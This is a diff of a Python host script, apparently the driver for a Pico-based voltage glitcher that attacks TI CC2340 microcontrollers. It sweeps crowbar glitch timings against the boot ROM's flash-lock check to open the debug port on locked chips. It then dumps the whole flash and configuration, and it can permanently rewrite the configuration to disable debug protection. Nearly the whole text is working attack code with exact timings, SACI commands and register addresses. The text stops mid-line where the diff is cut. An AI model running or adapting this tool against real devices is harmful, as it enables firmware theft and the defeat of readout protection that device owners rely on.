@@ -1,34 +1,37 @@
 #!/usr/bin/env python3
 # glitch_host.py - PC-side driver for the CC2340 Pico voltage glitcher.
 #
-# Loop per attempt:
-#   1. Pico ('P'): load the glitch pulse(s) (offset/width in 4 ns samples).
-#   2. Pico ('F'): reset the target and fire the crowbar at the swept offset.
-#                  t0 = nRST release; target is left powered + running.
-#   3. J-Link (pylink, raw CoreSight, NO core reset): read CFG-AP BOOTSTA and
-#      probe the AHB-AP. AHB-AP responding == the glitch opened debug == HIT.
+# Primary flow (what unlocks a locked CC2340 end-to-end):
+#   1. --saci-probe        confirm SWD + SACI reach the target.
+#   2. --tune-swd-pio      optional: auto-find the fastest stable PIO SWD rate.
+#   3. --pipeline-sweep    grid of (offset, width) cells around the ROM-derived
+#                          centre; on OPEN, dump flash + CCFG. Add
+#                          --pipeline-continue to score every cell.
+#   4. --pipeline          single-point extraction at the winning (offset, width).
+#                          Add --unlock-after-open (+ --unlock-confirm) to also
+#                          write an unlocked CCFG back via SACI PROG_CCFG.
 #
-# The J-Link must be wired to the target's SWDIO/SWCLK/GND ONLY. Its RESET pin
-# must be LEFT DISCONNECTED - the Pico owns nRST so the glitch stays
-# deterministic, and we must NOT let the probe reset the core (that would
-# re-lock a successful attempt). We therefore never call jl.connect() (which on
-# CC2340 does a SEC-AP RSTCTL reset); we bring the DP up with coresight_configure
-# and do raw AP/DP register access.
+# The Pico owns SWD, SACI, AHB-AP, the crowbar MOSFET gate, nRST, and the power
+# switch; see firmware/main.cpp. All attack-path probes are read-only or
+# recoverable except --unlock-confirm (CCFG write, one-shot, irreversible).
 #
-# Facts baked in (from the TI targetdb / boot-ROM RE, see findings doc):
+# Additional modes:
+#   --ahb-probe / --dump-flash / --blank-sweep / --tools-client
+#                          read-only (or recoverable) SACI/AHB-AP probes that
+#                          don't trigger the glitch engine.
+#   --charapp              charapp-referenced width/offset characterization
+#                          sweep against an UNLOCKED bench chip. Halts the core
+#                          over J-Link each shot, reads g_result, logs CSV.
+#
+# Deps:    pip install pyserial pylink-square (pylink only needed for --charapp).
+# Timings: Pico 250 MHz, 1 sample = 4 ns. All --*-ns are nanoseconds (snapped
+#          to a 4 ns grid); --*-ms are ms; --*-us are microseconds.
+#
+# Facts baked in for the J-Link path (see saci-tools/docs/):
 #   AP indices : AHB-AP = APSEL 0, CFG-AP = APSEL 1, SEC-AP = APSEL 2
 #   DP SELECT  : (APSEL << 24) | (APBANKSEL << 4)
-#   CFG-AP     : DEVICESTATUS @ offset 0x0C (bank0, AP reg 3)
-#                BOOTSTA = (DEVICESTATUS >> 8) & 0xFF
-#   AHB-AP     : IDR @ bank 0xF reg3 ; MEM-AP CSW/TAR/DRW = reg 0/1/3 bank0
-#   timebase   : Pico 250 MHz, 1 sample = 4 ns
-#
-# Deps: pip install pyserial pylink-square
-#
-# Example:
-#   ./glitch_host.py --port /dev/ttyACM0 \
-#       --start-ns 30000 --stop-ns 70000 --step-ns 100 \
-#       --width-ns 40 --dual-gap-ns 1500 --repeat 3 --csv sweep.csv
+#   CFG-AP     : DEVICESTATUS @ 0x0C  (bank0 AP reg 3); BOOTSTA = (devstat>>8)&0xFF
+#   AHB-AP     : IDR @ bank 0xF reg 3; MEM-AP CSW/TAR/DRW = reg 0/1/3 bank0
 #
 import sys, time, csv, argparse, struct
 
@@ -152,18 +155,6 @@ class Pico:
         'p0'/'p1' confirms the active transport."""
         cd16 = int(round((clkdiv or 0) * 16)) & 0xFFFF
         self.ser.write(b'p' + struct.pack('>BH', 1 if pio else 0, cd16))
-        return self._reply()
-
-    def set_pulses(self, pulses_samp):
-        # pulses_samp: list of (offset_samples, width_samples)
-        pkt = b'P' + bytes([len(pulses_samp)])
-        for off, w in pulses_samp:
-            pkt += struct.pack('>IH', off & 0xFFFFFFFF, w & 0xFFFF)
-        self.ser.write(pkt)
-        return self._reply()
-
-    def fire(self, power_cycle=False):
-        self.ser.write(b'F' + bytes([1 if power_cycle else 0]))
         return self._reply()
 
     def sweep_charapp(self, off_min, off_max, off_step,
@@ -301,18 +292,6 @@ class Pico:
                     print("  ... 0x%06X / 0x%06X" % (w * 4, length))
         return True, isolated_at
 
-    def path2_shot(self, offset_samp, width_samp, settle_ms=200):
-        """Fire a Pico-driven Path-2 shot (Stage 2).
-
-        POR target, bring up DP, SACI-arm, send TOOLS_CLIENT, fire glitch,
-        probe AHB-AP IDR. Returns the raw ASCII reply.
-        """
-        self.ser.write(b'Q' + struct.pack('>IHH',
-                                          offset_samp & 0xFFFFFFFF,
-                                          width_samp  & 0xFFFF,
-                                          settle_ms   & 0xFFFF))
-        return self._reply()
-
     def glitch_pipeline(self, offset_samp, width_samp, settle_ms=200, timeout_s=30.0,
                         cmd=b'K'):
         """Full one-shot glitch pipeline: POR -> SWD connect -> enter SACI ->
@@ -332,14 +311,6 @@ class Pico:
                                          width_samp  & 0xFFFF,
                                          settle_ms   & 0xFFFF))
         return self._reply(timeout_s=timeout_s)
-
-    def scope_test(self, width_us=10):
-        # start the 50 Hz GP16 pulse train (forever). Stop with stop_scope().
-        self.ser.write(b'X' + struct.pack('>HH', width_us & 0xFFFF, 0))
-
-    def stop_scope(self):
-        self.ser.write(b'z')         # any byte stops the loop; firmware then sends 'X.'
-        return self._reply()
 
     def prog_ccfg(self, ccfg_bytes, timeout_s=15.0):
         """DESTRUCTIVE: SACI PROG_CCFG a full 2048-byte CCFG image to 0x4E020000.
@@ -568,49 +539,6 @@ class Classifier:
         try: self.jl.close()
         except Exception: pass
 
-BOOTSTA_NAMES = {
-    0x00:"RESET",0x01:"COLD_BOOT",0x02:"SRAM_REP_DONE",0x03:"GENERAL_TRIMS",
-    0x20:"ENTERED_SACI",0x36:"WAIT_SWD_DISC",0x37:"EXITED_SACI",0x38:"WAITLOOP_DBG",
-    0x3E:"FAIL_SRAM_REPAIR",0x3F:"FAULT_HANDLER",0x80:"BLDR_MODE",0xC0:"APP_MODE",
-    0xC1:"APP_WAITLOOP_DBG",0xC2:"BLDR_START_INIT",0xFD:"APP_FAIL_NOAPP",
-    0xFE:"APP_FAIL_XFER",0xFF:"APP_FAULT",
-}
-def bname(b): return BOOTSTA_NAMES.get(b, "0x%02X" % b) if b is not None else "??"
-
-# Terminal fault states, plus "stuck in very early boot" => the glitch wedged
-# the core (possibly a PMU_01 lock-up: ~2.25 mA, NOT clearable by nRST - only a
-# VDDS < 1.0 V POR recovers it, which also tears the DP down).
-FAULT_BOOTSTA = {0x3E, 0x3F, 0xFD, 0xFE, 0xFF}
-def is_crash(r):
-    if not r["ok"]:              # probe couldn't even read CFG-AP => chip wedged
-        return True
-    b = r["bootsta"]
-    if b is None:
-        return True
-    if b in FAULT_BOOTSTA:
-        return True
-    if b <= 0x03:               # stuck before boot progressed (RESET..GENERAL_TRIMS)
-        return True
-    return False
-
-def recover(pico, cls, tries=3):
-    """POR the target (VDDS<1.0V) and re-establish the SWD DP. Returns True if
-    the chip comes back to a sane boot."""
-    for k in range(tries):
-        print("  [recover] crash -> POR (power-cycle) + DP re-init, try %d/%d" % (k+1, tries))
-        pico.por()                       # 'C': dip VDDS<1.0V then back; leaves running
-        if cls is None:
-            return True
-        cls.invalidate()                 # DP died with the chip -> force re-bring-up
-        time.sleep(0.05)
-        r = cls.classify()               # ensure_dp() re-runs the one line reset
-        if not is_crash(r):
-            print("  [recover] back up: BOOTSTA=%s" % bname(r["bootsta"]))
-            return True
-    print("  [recover] STILL crashed after %d PORs. If it's a PMU_01 hang,"
-          " increase --poff-us so VDDS actually dips < 1.0 V (bulk cap too big?)." % tries)
-    return False
-
 # --------------------------------------------------------- pipeline helpers
 def parse_pipeline_reply(reply):
     """Parse a 'J' pipeline reply string into a dict. Fields that weren't
@@ -721,798 +649,687 @@ def pipeline_unlock_ccfg(pico, args):
                   "default on next boot = debug fully open anyway).")
 
 
-# ------------------------------------------------------------------- sweep
-def main():
-    ap = argparse.ArgumentParser(description="CC2340 Pico glitch sweep")
+# ================================================================ argparse
+# Grouped so --help is readable. Flags stay flat on `args` for the dispatcher.
+
+def build_parser():
+    ap = argparse.ArgumentParser(description="CC2340 Pico glitch host")
     ap.add_argument("--port", required=True, help="Pico serial port, e.g. /dev/ttyACM0")
-    ap.add_argument("--start-ns", type=float, default=30000.0)
-    ap.add_argument("--stop-ns",  type=float, default=70000.0)
-    ap.add_argument("--step-ns",  type=float, default=100.0)
-    ap.add_argument("--width-ns", type=float, default=40.0, help="crowbar pulse width")
-    ap.add_argument("--dual-gap-ns", type=float, default=0.0,
-                    help="if >0, add a 2nd pulse this far after the first (the two Site-1 branches are ~1500 ns apart)")
-    ap.add_argument("--repeat", type=int, default=1, help="shots per offset")
-    ap.add_argument("--power-cycle", action="store_true", help="full POR before every shot")
-    ap.add_argument("--settle-ms", type=float, default=15.0,
-                    help="wait after fire for the target to FINISH booting before classifying "
-                         "(boot is ~260us; 'F' returns right after the ~45us glitch)")
-    ap.add_argument("--swd-pad", type=int, default=None,
-                    help="SWD SWCLK half-period padding (speed). 0 = fastest "
-                         "bit-bang; ~4000 ≈ 10 kHz capture speed. Omit to keep "
-                         "the firmware default. Tune down until SWD still reads "
-                         "reliably on your wiring.")
-    ap.add_argument("--swd-bringup-ms", type=int, default=None,
-                    help="SWD bring-up settle (ms) before the first IDCODE. "
-                         "Default 1000 (firmware). Lower it (e.g. 50) to speed up "
-                         "sweeps - each 'J' shot does 3 bring-ups. --pipeline-sweep "
-                         "applies 50 ms automatically unless you set this.")
-    ap.add_argument("--swd-pio", action="store_true",
-                    help="Use the PIO SWD transport instead of bit-bang (faster, "
-                         "deterministic). Validate on a scope before trusting it.")
-    ap.add_argument("--tune-swd-pio", action="store_true",
-                    help="Auto-find the fastest stable PIO SWD clkdiv: sweep "
-                         "slow->fast, read DPIDR N times per step, apply the "
-                         "fastest that passes all N (scaled by --tune-margin). "
-                         "Target must be powered and reachable over SWD.")
-    ap.add_argument("--tune-clkdiv-min",  type=float, default=1.0,
-                    help="tune: fastest clkdiv to try (clkdiv 1 ~= 50 MHz, the PIO floor; "
-                         "clkdiv 2 ~= 25 MHz)")
-    ap.add_argument("--tune-clkdiv-max",  type=float, default=20.0,
-                    help="tune: slowest/safest clkdiv to start from (20 ~= 2.5 MHz)")
-    ap.add_argument("--tune-clkdiv-step", type=float, default=0.5,
-                    help="tune: clkdiv step")
-    ap.add_argument("--tune-trials",      type=int,   default=100,
-                    help="tune: DPIDR reads per step (all must match to pass)")
-    ap.add_argument("--tune-margin",      type=float, default=1.3,
-                    help="tune: safety factor (>=1) applied to the fastest passing clkdiv")
-    ap.add_argument("--swd-pio-clkdiv", type=float, default=None,
-                    help="PIO SWD clock divider; bit rate ~= 250MHz/(5*clkdiv), "
-                         "e.g. 12.5 ≈ 4 MHz. Only meaningful with --swd-pio.")
-    ap.add_argument("--reset-us", type=int, default=10)
-    ap.add_argument("--poff-us", type=int, default=2000)
-    ap.add_argument("--pon-us",  type=int, default=2000)
-    ap.add_argument("--device", default="CC2340R5")
-    ap.add_argument("--speed", type=int, default=4000)
-    ap.add_argument("--jlink-serial", default=None)
-    ap.add_argument("--csv", default="sweep.csv")
-    ap.add_argument("--stop-on-hit", action="store_true")
-    ap.add_argument("--no-jlink", action="store_true", help="serial/timing test only, skip classification")
-    ap.add_argument("--scope", action="store_true",
-                    help="bench scope test: power on + pulse GP16 at 50 Hz (direct GPIO, "
-                         "bypasses the glitch engine) until Ctrl-C. Trigger your DSO on GP16 "
-                         "and watch VDDD to see if the crowbar actually pulls it down.")
-    ap.add_argument("--scope-us", type=int, default=10, help="scope-test pulse width (us)")
-    ap.add_argument("--check-noreset", action="store_true",
-                    help="prove SWD reads don't reset the core: bring DP up once, "
-                         "read BOOTSTA 12x with NO Pico activity, print them. Constant => safe.")
 
-    # ---- charapp mode: charapp-referenced width sweep -----------------------
-    ap.add_argument("--charapp", action="store_true",
-                    help="charapp-referenced width sweep. Pico waits for target DIO24 rising edge, "
-                         "fires one pulse at a fixed offset, waits for DIO24 falling edge, reports. "
-                         "Host halts the target, reads g_result over AHB-AP, logs CSV, ACKs. "
-                         "Pico PORs between shots and iterates pulse width.")
-    ap.add_argument("--charapp-offset-ns", type=float, default=0.0,
-                    help="charapp mode: single-offset shorthand (used when --charapp-omin-ns/"
-                         "--charapp-omax-ns are both omitted; they override this)")
-    ap.add_argument("--charapp-omin-ns",   type=float, default=None,
-                    help="charapp mode: minimum pulse offset in ns after DIO24 rising edge")
-    ap.add_argument("--charapp-omax-ns",   type=float, default=None,
-                    help="charapp mode: maximum pulse offset in ns")
-    ap.add_argument("--charapp-ostep-ns",  type=float, default=4.0,
-                    help="charapp mode: offset step in ns (default 4, == 1 sample)")
-    ap.add_argument("--charapp-wmin-ns",   type=float, default=16.0,
-                    help="charapp mode: minimum pulse width in ns (default 16, == 4 samples)")
-    ap.add_argument("--charapp-wmax-ns",   type=float, default=320.0,
-                    help="charapp mode: maximum pulse width in ns (default 320, == 80 samples)")
-    ap.add_argument("--charapp-wstep-ns",  type=float, default=4.0,
-                    help="charapp mode: pulse width step in ns (default 4, == 1 sample)")
-    ap.add_argument("--charapp-edge-timeout-ms", type=int, default=500,
-                    help="charapp mode: per-edge wait timeout in ms")
-    ap.add_argument("--charapp-settle-ms",       type=int, default=50,
-                    help="charapp mode: wait after POR before arming next shot (ms)")
-    ap.add_argument("--charapp-repeats",         type=int, default=1,
-                    help="charapp mode: number of shots per (offset, width) cell. "
-                         "At a fixed offset this is just shots per width. Default 1. "
-                         "Higher values give statistical confidence per cell at a linear "
-                         "cost in sweep time.")
-    ap.add_argument("--charapp-result-base",     type=lambda s: int(s, 0),
-                    default=0x20001000,
-                    help="charapp mode: base address of g_result in target SRAM")
+    # ---- mode selection -----------------------------------------------------
+    m = ap.add_argument_group("modes (pick one)")
+    m.add_argument("--saci-probe", action="store_true",
+                   help="Stage 1: tell the Pico to probe SACI over its own SWD "
+                        "(GP18=SWCLK, GP19=SWDIO). Runs read-only probes 1-5 "
+                        "(NOP, GET_DIE_ID, REQ_PWD_ID, GET_CCFG_USER_REC, "
+                        "VERIFY_MAIN blank sector 0). Prints the Pico's reply. "
+                        "Target must be powered and sitting in SACI (fresh boot).")
+    m.add_argument("--blank-sweep", action="store_true",
+                   help="Pico-driven VERIFY_MAIN blank-check of all 256 main "
+                        "sectors ('B', read-only). Takes ~10-20 s. Prints "
+                        "blank/!blank/denied/err counts.")
+    m.add_argument("--tools-client", action="store_true",
+                   help="Pico-driven SACI TOOLS_CLIENT probe, then EXIT ('G'). "
+                        "STATE-CHANGING: on success leaves the chip in TOOLS "
+                        "tier (clears at POR); follow with --ahb-probe.")
+    m.add_argument("--ahb-probe", action="store_true",
+                   help="Pico-driven AHB-AP probe over SWD ('A'): DP bring-up, "
+                        "read AHB-AP IDR (+ CPUID/VTOR if open). A non-zero IDR "
+                        "means the core memory bus is open.")
+    m.add_argument("--dump-flash", metavar="OUTFILE", default=None,
+                   help="Read memory/flash via the Pico's AHB-AP into OUTFILE "
+                        "(binary, little-endian). Set --dump-start / --dump-len. "
+                        "Brings the DP up first; run --tools-client beforehand if "
+                        "the part needs TOOLS tier. Stops and reports the address "
+                        "if the region is isolated/firewalled.")
+    m.add_argument("--pipeline", action="store_true",
+                   help="Full one-shot glitch pipeline: POR -> SWD -> SACI -> "
+                        "TOOLS_CLIENT -> fire the wavetable -> probe AHB-AP. On "
+                        "OPEN it dumps main flash + CCFG. Set --pipeline-offset-ns "
+                        "/ -width-ns / -settle-ms / -retries / -anchor.")
+    m.add_argument("--pipeline-sweep", action="store_true",
+                   help="Sweep the glitch pipeline over an offset x width grid, "
+                        "logging every shot to CSV and (by default) stopping to "
+                        "dump flash+CCFG on the first OPEN. Uses the ranges below.")
+    m.add_argument("--charapp", action="store_true",
+                   help="charapp-referenced width sweep. Pico waits for target DIO24 rising edge, "
+                        "fires one pulse at a fixed offset, waits for DIO24 falling edge, reports. "
+                        "Host halts the target, reads g_result over AHB-AP, logs CSV, ACKs. "
+                        "Pico PORs between shots and iterates pulse width.")
+    m.add_argument("--tune-swd-pio", action="store_true",
+                   help="Auto-find the fastest stable PIO SWD clkdiv: sweep "
+                        "slow->fast, read DPIDR N times per step, apply the "
+                        "fastest that passes all N (scaled by --tune-margin). "
+                        "Target must be powered and reachable over SWD.")
 
-    # ---- Pico-driven SACI (no J-Link) ---------------------------------------
-    ap.add_argument("--saci-probe", action="store_true",
-                    help="Stage 1: tell the Pico to probe SACI over its own SWD "
-                         "(GP18=SWCLK, GP19=SWDIO). Runs read-only probes 1-5 "
-                         "(NOP, GET_DIE_ID, REQ_PWD_ID, GET_CCFG_USER_REC, "
-                         "VERIFY_MAIN blank sector 0). Prints the Pico's reply. "
-                         "Target must be powered and sitting in SACI (fresh boot).")
-    ap.add_argument("--blank-sweep", action="store_true",
-                    help="Pico-driven VERIFY_MAIN blank-check of all 256 main "
-                         "sectors ('B', read-only). Takes ~10-20 s. Prints "
-                         "blank/!blank/denied/err counts.")
-    ap.add_argument("--tools-client", action="store_true",
-                    help="Pico-driven SACI TOOLS_CLIENT probe, then EXIT ('G'). "
-                         "STATE-CHANGING: on success leaves the chip in TOOLS "
-                         "tier (clears at POR); follow with --ahb-probe.")
-    ap.add_argument("--ahb-probe", action="store_true",
-                    help="Pico-driven AHB-AP probe over SWD ('A'): DP bring-up, "
-                         "read AHB-AP IDR (+ CPUID/VTOR if open). A non-zero IDR "
-                         "means the core memory bus is open.")
-    ap.add_argument("--dump-flash", metavar="OUTFILE", default=None,
-                    help="Read memory/flash via the Pico's AHB-AP into OUTFILE "
-                         "(binary, little-endian). Set --dump-start / --dump-len. "
-                         "Brings the DP up first; run --tools-client beforehand if "
-                         "the part needs TOOLS tier. Stops and reports the address "
-                         "if the region is isolated/firewalled.")
-    ap.add_argument("--dump-start", type=lambda s: int(s, 0), default=0x0,
-                    help="--dump-flash start address (default 0x0)")
-    ap.add_argument("--dump-len",   type=lambda s: int(s, 0), default=0x1000,
-                    help="--dump-flash length in bytes (default 0x1000)")
-    ap.add_argument("--path2", action="store_true",
-                    help="Stage 2: one Pico-driven Path-2 shot. PORs the target, "
-                         "sends TOOLS_CLIENT (0x17) over SWD, fires the glitch "
-                         "wavetable, probes AHB-AP IDR. Use --path2-offset-ns / "
-                         "--path2-width-ns to set pulse parameters.")
-    ap.add_argument("--path2-offset-ns", type=float, default=0.0,
-                    help="path2 mode: pulse offset in ns from end-of-SACI")
-    ap.add_argument("--path2-width-ns",  type=float, default=40.0,
-                    help="path2 mode: pulse width in ns")
-    ap.add_argument("--path2-settle-ms", type=int,   default=200,
-                    help="path2 mode: settle time between POR and DP bring-up (ms)")
+    # ---- SWD transport ------------------------------------------------------
+    t = ap.add_argument_group("SWD transport (Pico side)")
+    t.add_argument("--swd-pio", action="store_true",
+                   help="Use the PIO SWD transport instead of bit-bang (faster, "
+                        "deterministic). Validate on a scope before trusting it.")
+    t.add_argument("--swd-pio-clkdiv", type=float, default=None,
+                   help="PIO SWD clock divider; bit rate ~= 250MHz/(5*clkdiv), "
+                        "e.g. 12.5 ≈ 4 MHz. Only meaningful with --swd-pio.")
+    t.add_argument("--swd-pad", type=int, default=None,
+                   help="SWD SWCLK half-period padding (speed). 0 = fastest "
+                        "bit-bang; ~4000 ≈ 10 kHz capture speed. Omit to keep "
+                        "the firmware default. Tune down until SWD still reads "
+                        "reliably on your wiring.")
+    t.add_argument("--swd-bringup-ms", type=int, default=None,
+                   help="SWD bring-up settle (ms) before the first IDCODE. "
+                        "Default 1000 (firmware). Lower it (e.g. 50) to speed up "
+                        "sweeps - each 'J' shot does 3 bring-ups. --pipeline-sweep "
+                        "applies 50 ms automatically unless you set this.")
 
-    # ---- full glitch pipeline (then dump) -----------------------------------
-    ap.add_argument("--pipeline", action="store_true",
-                    help="Full one-shot glitch pipeline: POR -> SWD -> SACI -> "
-                         "TOOLS_CLIENT -> fire the wavetable -> probe AHB-AP. On "
-                         "OPEN it dumps main flash + CCFG. Set --pipeline-offset-ns "
-                         "/ -width-ns / -settle-ms / -retries / -anchor.")
-    ap.add_argument("--pipeline-anchor", choices=("send", "response"), default="send",
-                    help="pipeline fire anchor: 'send' (default, cmd 'K') fires off "
-                         "our own 0x17 send -- zero-jitter, offset is the ROM-cycle "
-                         "count to the FLBLCK ldr; 'response' (cmd 'J') fires on the "
-                         "RX-ready poll (~us jitter). Offsets differ between the two.")
-    ap.add_argument("--pipeline-offset-ns", type=float, default=0.0,
-                    help="pipeline: pulse offset (ns) after the fire anchor")
-    ap.add_argument("--pipeline-width-ns",  type=float, default=40.0,
-                    help="pipeline: pulse width (ns)")
-    ap.add_argument("--pipeline-settle-ms", type=int,   default=200,
-                    help="pipeline: settle time after POR before SWD bring-up (ms)")
-    ap.add_argument("--pipeline-retries",   type=int,   default=1,
-                    help="pipeline: number of shots to attempt until OPEN=1")
-    ap.add_argument("--pipeline-flash",     default="flash_dump.bin",
-                    help="pipeline: main-flash output file on success")
-    ap.add_argument("--pipeline-flash-len", type=lambda s: int(s, 0), default=0x80000,
-                    help="pipeline: main-flash dump length (default 0x80000 = 512 KB)")
-    ap.add_argument("--unlock-after-open", action="store_true",
-                    help="DESTRUCTIVE: after a successful --pipeline shot that opens AHB-AP and "
-                         "dumps flash+CCFG, modify the dumped CCFG to permissions=0xAAAAAAAA + "
-                         "debugCfg.authorization=OPEN, recompute all 4 part CRCs, and PROG_CCFG "
-                         "it back via SACI. Default is DRY RUN — prints the diff but does not "
-                         "write. Requires --unlock-confirm to actually modify the target. The "
-                         "target's current CCFG must have allowFlashProgram=ALLOW (checked from "
-                         "the dumped bytes before writing).")
-    ap.add_argument("--unlock-confirm", action="store_true",
-                    help="Together with --unlock-after-open: actually send SACI PROG_CCFG to the "
-                         "target. The chip's debug-lock state changes permanently on the next POR.")
-    ap.add_argument("--unlock-save", default=None,
-                    help="Together with --unlock-after-open: also save the modified CCFG image to "
-                         "this path (useful for review in dry-run mode).")
-    ap.add_argument("--pipeline-ccfg",      default="ccfg_dump.bin",
-                    help="pipeline: CCFG output file on success (region 0x4E020000)")
+    # ---- --tune-swd-pio -----------------------------------------------------
+    g = ap.add_argument_group("--tune-swd-pio options")
+    g.add_argument("--tune-clkdiv-min",  type=float, default=1.0,
+                   help="fastest clkdiv to try (clkdiv 1 ~= 50 MHz, the PIO floor; "
+                        "clkdiv 2 ~= 25 MHz)")
+    g.add_argument("--tune-clkdiv-max",  type=float, default=20.0,
+                   help="slowest/safest clkdiv to start from (20 ~= 2.5 MHz)")
+    g.add_argument("--tune-clkdiv-step", type=float, default=0.5, help="clkdiv step")
+    g.add_argument("--tune-trials",      type=int,   default=100,
+                   help="DPIDR reads per step (all must match to pass)")
+    g.add_argument("--tune-margin",      type=float, default=1.3,
+                   help="safety factor (>=1) applied to the fastest passing clkdiv")
 
-    # ---- pipeline sweep: offset x width grid of 'J' shots --------------------
-    ap.add_argument("--pipeline-sweep", action="store_true",
-                    help="Sweep the glitch pipeline over an offset x width grid, "
-                         "logging every shot to CSV and (by default) stopping to "
-                         "dump flash+CCFG on the first OPEN. Uses the ranges below.")
-    ap.add_argument("--pipeline-omin-ns",  type=float, default=0.0,
-                    help="sweep: min pulse offset (ns) after the response-ready moment")
-    ap.add_argument("--pipeline-omax-ns",  type=float, default=12000.0,
-                    help="sweep: max pulse offset (ns)")
-    ap.add_argument("--pipeline-ostep-ns", type=float, default=100.0,
-                    help="sweep: offset step (ns)")
-    ap.add_argument("--pipeline-wmin-ns",  type=float, default=16.0,
-                    help="sweep: min pulse width (ns)")
-    ap.add_argument("--pipeline-wmax-ns",  type=float, default=80.0,
-                    help="sweep: max pulse width (ns)")
-    ap.add_argument("--pipeline-wstep-ns", type=float, default=16.0,
-                    help="sweep: width step (ns)")
-    ap.add_argument("--pipeline-csv",      default="pipeline_sweep.csv",
-                    help="sweep: CSV log of every shot")
-    ap.add_argument("--pipeline-continue", action="store_true",
-                    help="sweep: keep going after an OPEN (map the whole grid) "
-                         "instead of stopping to dump on the first hit")
+    # ---- power/reset timings ------------------------------------------------
+    g = ap.add_argument_group("power / reset timings")
+    g.add_argument("--reset-us", type=int, default=10)
+    g.add_argument("--poff-us",  type=int, default=2000)
+    g.add_argument("--pon-us",   type=int, default=2000)
 
-    args = ap.parse_args()
+    # ---- J-Link (needed only for --charapp) ---------------------------------
+    g = ap.add_argument_group("J-Link (only for --charapp)")
+    g.add_argument("--device", default="CC2340R5")
+    g.add_argument("--speed",  type=int, default=4000)
+    g.add_argument("--jlink-serial", default=None)
 
-    # Guard: the --pipeline-* options only take effect under --pipeline or
-    # --pipeline-sweep. Given on their own they were silently ignored and the
-    # script fell through to the J-Link sweep at the bottom of main() -- which
-    # opens a J-Link (even though the Pico pipeline does not use one) and PORs
-    # the target. Fail loudly with a hint instead of doing the wrong thing.
-    if (any(a.startswith("--pipeline-") for a in sys.argv)
-            and not (args.pipeline or args.pipeline_sweep)):
-        ap.error("--pipeline-* options require --pipeline or --pipeline-sweep "
-                 "(did you mean to add --pipeline-sweep?)")
+    # ---- --dump-flash -------------------------------------------------------
+    g = ap.add_argument_group("--dump-flash options")
+    g.add_argument("--dump-start", type=lambda s: int(s, 0), default=0x0,
+                   help="start address (default 0x0)")
+    g.add_argument("--dump-len",   type=lambda s: int(s, 0), default=0x1000,
+                   help="length in bytes (default 0x1000)")
 
+    # ---- --pipeline / --pipeline-sweep (shared) -----------------------------
+    g = ap.add_argument_group("--pipeline / --pipeline-sweep options")
+    g.add_argument("--pipeline-anchor", choices=("send", "response"), default="send",
+                   help="fire anchor: 'send' (default, cmd 'K') fires off "
+                        "our own 0x17 send -- zero-jitter, offset is the ROM-cycle "
+                        "count to the FLBLCK ldr; 'response' (cmd 'J') fires on the "
+                        "RX-ready poll (~us jitter). Offsets differ between the two.")
+    g.add_argument("--pipeline-settle-ms", type=int, default=200,
+                   help="settle time after POR before SWD bring-up (ms)")
+    g.add_argument("--pipeline-retries",   type=int, default=1,
+                   help="--pipeline: number of shots to attempt until OPEN=1. "
+                        "--pipeline-sweep: shots per cell.")
+    g.add_argument("--pipeline-offset-ns", type=float, default=0.0,
+                   help="--pipeline: pulse offset (ns) after the fire anchor")
+    g.add_argument("--pipeline-width-ns",  type=float, default=40.0,
+                   help="--pipeline: pulse width (ns)")
+    g.add_argument("--pipeline-omin-ns",   type=float, default=0.0,
+                   help="--pipeline-sweep: min pulse offset (ns)")
+    g.add_argument("--pipeline-omax-ns",   type=float, default=12000.0,
+                   help="--pipeline-sweep: max pulse offset (ns)")
+    g.add_argument("--pipeline-ostep-ns",  type=float, default=100.0,
+                   help="--pipeline-sweep: offset step (ns)")
+    g.add_argument("--pipeline-wmin-ns",   type=float, default=16.0,
+                   help="--pipeline-sweep: min pulse width (ns)")
+    g.add_argument("--pipeline-wmax-ns",   type=float, default=80.0,
+                   help="--pipeline-sweep: max pulse width (ns)")
+    g.add_argument("--pipeline-wstep-ns",  type=float, default=16.0,
+                   help="--pipeline-sweep: width step (ns)")
+    g.add_argument("--pipeline-continue",  action="store_true",
+                   help="--pipeline-sweep: keep going after an OPEN (map the whole grid) "
+                        "instead of stopping to dump on the first hit")
+    g.add_argument("--pipeline-flash",     default="flash_dump.bin",
+                   help="main-flash output file on success")
+    g.add_argument("--pipeline-flash-len", type=lambda s: int(s, 0), default=0x80000,
+                   help="main-flash dump length (default 0x80000 = 512 KB)")
+    g.add_argument("--pipeline-ccfg",      default="ccfg_dump.bin",
+                   help="CCFG output file on success (region 0x4E020000)")
+    g.add_argument("--pipeline-csv",       default="pipeline_sweep.csv",
+                   help="--pipeline-sweep: CSV log of every shot")
+
+    # ---- CCFG unlock (destructive; with --pipeline only) --------------------
+    g = ap.add_argument_group("CCFG unlock (destructive, with --pipeline only)")
+    g.add_argument("--unlock-after-open", action="store_true",
+                   help="DESTRUCTIVE: after a successful --pipeline shot that opens AHB-AP and "
+                        "dumps flash+CCFG, modify the dumped CCFG to permissions=0xAAAAAAAA + "
+                        "debugCfg.authorization=OPEN, recompute all 4 part CRCs, and PROG_CCFG "
+                        "it back via SACI. Default is DRY RUN — prints the diff but does not "
+                        "write. Requires --unlock-confirm to actually modify the target. The "
+                        "target's current CCFG must have allowFlashProgram=ALLOW (checked from "
+                        "the dumped bytes before writing).")
+    g.add_argument("--unlock-confirm", action="store_true",
+                   help="Together with --unlock-after-open: actually send SACI PROG_CCFG to the "
+                        "target. The chip's debug-lock state changes permanently on the next POR.")
+    g.add_argument("--unlock-save", default=None,
+                   help="Together with --unlock-after-open: also save the modified CCFG image to "
+                        "this path (useful for review in dry-run mode).")
+
+    # ---- --charapp ----------------------------------------------------------
+    g = ap.add_argument_group("--charapp options")
+    g.add_argument("--charapp-offset-ns", type=float, default=0.0,
+                   help="single-offset shorthand (used when --charapp-omin-ns/"
+                        "--charapp-omax-ns are both omitted; they override this)")
+    g.add_argument("--charapp-omin-ns",   type=float, default=None,
+                   help="minimum pulse offset in ns after DIO24 rising edge")
+    g.add_argument("--charapp-omax-ns",   type=float, default=None,
+                   help="maximum pulse offset in ns")
+    g.add_argument("--charapp-ostep-ns",  type=float, default=4.0,
+                   help="offset step in ns (default 4, == 1 sample)")
+    g.add_argument("--charapp-wmin-ns",   type=float, default=16.0,
+                   help="minimum pulse width in ns (default 16, == 4 samples)")
+    g.add_argument("--charapp-wmax-ns",   type=float, default=320.0,
+                   help="maximum pulse width in ns (default 320, == 80 samples)")
+    g.add_argument("--charapp-wstep-ns",  type=float, default=4.0,
+                   help="pulse width step in ns (default 4, == 1 sample)")
+    g.add_argument("--charapp-edge-timeout-ms", type=int, default=500,
+                   help="per-edge wait timeout in ms")
+    g.add_argument("--charapp-settle-ms",       type=int, default=50,
